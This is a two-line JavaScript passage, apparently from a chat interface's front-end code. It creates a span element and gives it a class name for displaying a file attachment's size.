 
     const size = document.createElement("span");
     size.className = "cloud-chat-file-chip-size";
